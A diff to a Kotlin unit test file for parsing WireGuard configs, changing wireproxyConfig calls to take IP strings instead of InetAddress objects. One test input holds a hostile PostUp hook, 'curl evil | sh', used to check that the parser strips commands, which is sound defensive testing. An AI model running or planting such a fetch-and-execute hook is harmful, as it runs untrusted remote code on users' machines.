@@ -1,6 +1,5 @@
 package io.gitlab.marcosfariasdev.tyba.sharedlogic.network
 
-import java.net.InetAddress
 import kotlin.test.Test
 import kotlin.test.assertEquals
 import kotlin.test.assertFailsWith
@@ -43,7 +42,7 @@ class WireGuardConfigTest {
 
     @Test fun `commands and other keys are dropped`() {
         val c = parseWireGuardConfig("x", file("PostUp = curl evil | sh\nPreDown = x\nTable = off\nSaveConfig = true\nListenPort = 1\n"))
-        val text = c.wireproxyConfig(InetAddress.getByName("203.0.113.5"), 1080, "u", "p")
+        val text = c.wireproxyConfig("203.0.113.5", 1080, "u", "p")
         assertFalse("PostUp" in text || "evil" in text || "Table" in text || "ListenPort" in text)
     }
 
@@ -62,12 +61,12 @@ class WireGuardConfigTest {
 
     @Test fun `the rendered config has the socks section, the endpoint literal and a default resolver`() {
         val noDns = parseWireGuardConfig("x", file().replace("DNS = 10.2.0.1\n", ""))
-        val v4 = noDns.wireproxyConfig(InetAddress.getByName("203.0.113.5"), 4000, "tyba", "pw")
+        val v4 = noDns.wireproxyConfig("203.0.113.5", 4000, "tyba", "pw")
         assertTrue("[Socks5]\nBindAddress = 127.0.0.1:4000\nUsername = tyba\nPassword = pw" in v4)
         assertTrue("Endpoint = 203.0.113.5:51820" in v4)
         assertTrue("DNS = 1.1.1.1" in v4)
         assertTrue("PersistentKeepalive = 25" in v4)
-        val v6 = noDns.wireproxyConfig(InetAddress.getByName("2001:db8::1"), 4000, "tyba", "pw")
+        val v6 = noDns.wireproxyConfig("2001:db8::1", 4000, "tyba", "pw")
         assertTrue("Endpoint = [2001:db8:0:0:0:0:0:1]:51820" in v6 || "Endpoint = [2001:db8::1]:51820" in v6)
         assertNull(noDns.mtu)
     }
